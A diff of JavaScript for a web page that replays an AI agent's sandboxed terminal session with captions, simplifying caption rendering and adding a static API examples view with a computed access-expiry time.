     // the host column (dark): one beat of yours at a time
     function cmdHtml(t) { return hl(t); }   // the command as it was typed: no other agent's name on a recorded line
@@ -2096,8 +2203,8 @@ scripts/kvm_proof.sh</pre>
       text = text || b.cap; if (!text) return;
       if (held) { var hp = $('p', held); hp.style.opacity = '0'; setTimeout(function () { hp.innerHTML = fmt(text); hp.style.opacity = ''; }, 140); return; }
       if (!c) return;
-      var n = document.createElement('div'); n.className = 'pl-card pl-note' + (instant ? ' instant' : ''); n.setAttribute('data-a', ACTORS[b.who] || ''); n.setAttribute('data-b', b.k);
-      n.innerHTML = '<span class="pl-hwho">' + esc(b.who || '') + '</span><p>' + fmt(text) + '</p>';
+      var n = document.createElement('div'); n.className = 'pl-card pl-note' + (instant ? ' instant' : ''); n.setAttribute('data-b', b.k);
+      n.innerHTML = '<p>' + fmt(text) + '</p>';
       $$('.pl-note', stackEl).forEach(function (o) { o.classList.add('old'); });
       var prev = $$('.pl-note:not(.gone)', stackEl).pop();
       stackEl.appendChild(n); n.style.top = Math.max(noteTop(n, c), prev ? prev.offsetTop + prev.offsetHeight + 6 : 0) + 'px';
@@ -2114,17 +2221,14 @@ scripts/kvm_proof.sh</pre>
     var CAPS2 = { host: { el: hcap, cards: $$('.pl-card', hcap), i: 0, b: null }, vm: { el: cap, cards: $$('.pl-card', cap), i: 0, b: null } };
     // cinema: the host caption belongs to the frame, at its foot across both panes, not to the strip under the terminal
     if (calloutV === 'cinema') { stage.appendChild(hcap); stage.appendChild(cap); }
-    var ACTORS = { 'By hand': 'you', 'The agent': 'agent', 'hostside': 'host', 'The tracker': 'tracker' };
-    function hideCap() { revealAll(); [CAPS2.host, CAPS2.vm].forEach(function (c) { c.cards.forEach(function (x) { x.classList.remove('on'); }); c.el.classList.remove('on'); c.b = null; }); stage.classList.remove('side-host', 'side-vm'); }
+    function hideCap() { [CAPS2.host, CAPS2.vm].forEach(function (c) { c.cards.forEach(function (x) { x.classList.remove('on'); }); c.el.classList.remove('on'); c.b = null; }); stage.classList.remove('side-host', 'side-vm'); }
     // a host beat's caption sits under the host terminal; a mark's at the foot of the sandbox pane
     function setCap(b, on) {
       var host = b.kind === 'host', T = host ? CAPS2.host : CAPS2.vm, O = host ? CAPS2.vm : CAPS2.host;
       if (T.b !== b) {
         var next = T.cards[1 - T.i], prev = T.cards[T.i];
-        $('span', next).textContent = b.who || ''; next.setAttribute('data-a', ACTORS[b.who] || ''); var np = $('p', next); np.innerHTML = fmt(b.cap); np.setAttribute('aria-hidden', 'true');
-        var sr = $('.pl-sr', next); if (!sr) { sr = document.createElement('span'); sr.className = 'pl-sr'; next.appendChild(sr); } sr.textContent = plainCap(b.cap);
+        $('p', next).innerHTML = fmt(b.cap);
         $$('.pl-also', next).forEach(function (x) { next.removeChild(x); }); if (b.logos) next.insertAdjacentHTML('beforeend', LOGOS);
-        reveal(np);
         next.classList.add('on'); prev.classList.remove('on'); T.i = 1 - T.i; T.b = b;
       }
       T.el.classList.add('on');
@@ -2230,7 +2334,7 @@ scripts/kvm_proof.sh</pre>
       clearT(); running = false; waitNext = false; if (nextB) nextB.hidden = true; cur = k; var b = beats[k];
       dashState(k, "now"); setShot(b.shot, false); resetVm(); fillTo(b.p); unfocus(); paintHostSettled(k);
       if (b.kind === 'mark') focus(b.m, 0);
-      paintFile(b.file); if (b.cap) { setCap(b, true); revealAll(); } else hideCap(); drawStack(k); if (b.kind === 'host' && (b.h.hl || b.h.cmdhl) && b.cap) outFocus(b); again.hidden = true; setState();
+      paintFile(b.file); if (b.cap) setCap(b, true); else hideCap(); drawStack(k); if (b.kind === 'host' && (b.h.hl || b.h.cmdhl) && b.cap) outFocus(b); again.hidden = true; setState();
       if (b.kind === 'mark') requestAnimationFrame(drawLink);
       if (b.kind === 'host') keepClear();
     }
@@ -2277,7 +2381,7 @@ scripts/kvm_proof.sh</pre>
     // a caption for a part of the command: the beat's note in the stack (its text changes in place), the caption card elsewhere
     function noteCap(b, text) {
       if (soloStack(b)) { pushNote(b, true, text); return; }
-      setCap({ kind: 'host', cap: text, who: b.who, tip: b.tip }, true);
+      setCap({ kind: 'host', cap: text, tip: b.tip }, true);
     }
     // what there is to read in the output just printed: a non-blank line and a character of it each have their time
     function outHold(b) {
@@ -2309,7 +2413,8 @@ scripts/kvm_proof.sh</pre>
       clearT(); running = true; waitNext = false; if (nextB) nextB.hidden = true; cur = k; var b = beats[k];
       if (shown > b.p || k === 0) { resetVm(); }
       again.hidden = true; setState(); dashState(k, 'run', estimate(k));
-      if (k === 0) { hideCap(); setShot(0, false); clearStack(); stage.classList.toggle('stack', stackOn()); } paintFile(null); hideLink(); unfocus();
+      if (k === 0) { hideCap(); setShot(0, false); clearStack(); stage.classList.toggle('stack', stackOn()); }
+      paintFile(null); hideLink(); unfocus();
       later(function () {
         // the caption comes with its beat, before the command types or the lines stream; it replaces the last one
         if (b.cap && !soloStack(b)) { if (b.kind === 'host' && b.h.parts) noteCap(b, b.h.parts[0][1]); else setCap(b, true); }
@@ -2433,7 +2538,7 @@ scripts/kvm_proof.sh</pre>
       var cb = document.createElement('button'); cb.type = 'button'; cb.className = 'pl-chap';
       var cbt = C.title.replace(/`/g, '');
       cb.innerHTML = '<span>' + (c + 1) + '</span> ' + esc(C.name); cb.title = C.name + ' — ' + cbt;
-      cb.setAttribute('aria-label', 'Chapter ' + (c + 1) + ': ' + C.name + '. ' + cbt + '. Go to the first step');
+      cb.setAttribute('aria-label', 'Chapter ' + (c + 1) + ': ' + C.name + '. ' + cbt + ' Go to the first step');
       cb.addEventListener('click', function () { go(C.first); });
       var row = document.createElement('div'); row.className = 'pl-dashes';
       ks.forEach(function (b, j) {
@@ -2480,7 +2585,7 @@ scripts/kvm_proof.sh</pre>
     }
     var CTL = 'a, button, input, textarea, select, summary, [contenteditable]';
     document.addEventListener('keydown', function (e) {
-      if (e.altKey || e.ctrlKey || e.metaKey || e.shiftKey || posterOn) return;
+      if (e.altKey || e.ctrlKey || e.metaKey || e.shiftKey || posterOn || root.classList.contains('api-view')) return;
       var t = e.target, inside = root.contains(t), ctl = !!(t && t.closest && t.closest(CTL)), field = t && /^(INPUT|TEXTAREA|SELECT)$/.test(t.tagName);
       if (field || (ctl && !inside)) return;
       if (e.key === 'ArrowRight' && (inside || inView())) { e.preventDefault(); skip(); }
@@ -2494,7 +2599,7 @@ scripts/kvm_proof.sh</pre>
       if (window.getSelection().toString()) return;
       if (touchOnly) skip(); else toggle();
     });
-    addEventListener('resize', function () { if (!running) { var k = cur, w = waitNext; settle(k); if (w) showNext(k); } });
+    addEventListener('resize', function () { if (!running && !root.classList.contains('api-view')) { var k = cur, w = waitNext; settle(k); if (w) showNext(k); } });
     // the poster: the session starts only when asked
     var posterEl = $('.pl-poster', root), bigS = $('.pl-eta', root), hcol = $('.pl-hostcol', root), vbox = $('.pl-vmbox', root);
     // the run time: the same per-beat estimate the progress dashes use, summed (so it follows ?pace=), said in whole minutes
@@ -2515,9 +2620,9 @@ scripts/kvm_proof.sh</pre>
     function showPoster(mode) {
       var focused = document.activeElement === playB;
       var end = mode === 'again';
-      $('.pl-cover h3', root).textContent = end ? 'The fix is merged. The grant has expired.' : coverTitle;
+      $('.pl-cover h3', root).textContent = end ? 'The comment is posted. Write access has expired.' : coverTitle;
       $('.pl-cover p', root).textContent = end
-        ? 'The agent posted its comment. Ten minutes after the grant, ticket access is read-only again. Play again to see it from the start.'
+        ? 'The agent can still read tickets. The keys stayed on the host.'
         : coverText;
       $('.pl-cover', root).appendChild(playB);
       posterOn = true; stage.classList.add('poster'); root.classList.add('is-poster'); posterEl.hidden = false;
@@ -2550,6 +2655,63 @@ scripts/kvm_proof.sh</pre>
     function continueNext() { var k = cur; waitNext = false; nextB.hidden = true; interacted = true; started = true; auto = true; runBeat(k + 1); syncPlay(); }
     nextB.addEventListener('click', continueNext);
     settle(0); showPoster('start');
+    // The examples are static. Switching views pauses playback at the current step.
+    var api = $('#api', root), views = $('.pl-views', root);
+    var examples = $$('article', api), actions = $('.api-actions', api);
+    function showExample(index) {
+      examples.forEach(function (example, i) {
+        example.hidden = i !== index;
+        actions.children[i].setAttribute('aria-pressed', i === index);
+      });
+    }
+    examples.forEach(function (example, i) {
+      var heading = $('h4', example), button = document.createElement('button');
+      button.type = 'button'; button.textContent = heading.textContent; heading.hidden = true;
+      button.addEventListener('click', function () { showExample(i); });
+      actions.appendChild(button);
+    });
+    showExample(0);
+    var duration = $('.api-time select', api);
+    function showExpiry() {
+      var ms = Number(duration.value) * 60000;
+      $('#api-ms', api).textContent = ms;
+      $('#api-end', api).textContent = new Date(Date.UTC(2026, 11, 20, 22, 20) + ms).toISOString();
+    }
+    duration.addEventListener('change', showExpiry);
+    showExpiry(); duration.parentElement.hidden = false;
+    function showApi(on) {
+      if (on) pauseSession();
+      root.classList.toggle('api-view', on);
+      api.hidden = !on;
+      $$('button', views).forEach(function (button) {
+        button.setAttribute('aria-pressed', (button.dataset.view === 'api') === on);
+      });
+      if (!on && !posterOn) {
+        var betweenChapters = waitNext;
+        settle(cur);
+        if (betweenChapters) showNext(cur);
+      }
+    }
+    api.hidden = true; views.hidden = false;
+    $$('button', views).forEach(function (button) {
+      button.addEventListener('click', function () {
+        var on = button.dataset.view === 'api';
+        if (on === !api.hidden) return;
+        showApi(on);
+        history.replaceState(null, '', on ? '#api' : '#player');
+        root.scrollIntoView({block: 'start'});
+      });
+    });
+    function syncView() {
+      if (location.hash === '#api') {
+        showApi(true);
+        root.scrollIntoView({block: 'start'});
+      } else if (location.hash === '#player' && !api.hidden) showApi(false);
+    }
+    addEventListener('hashchange', syncView);
+    $('[data-go="player"]').addEventListener('click', function () { if (!api.hidden) showApi(false); });
+    syncView();
+
   })();
 })();
 
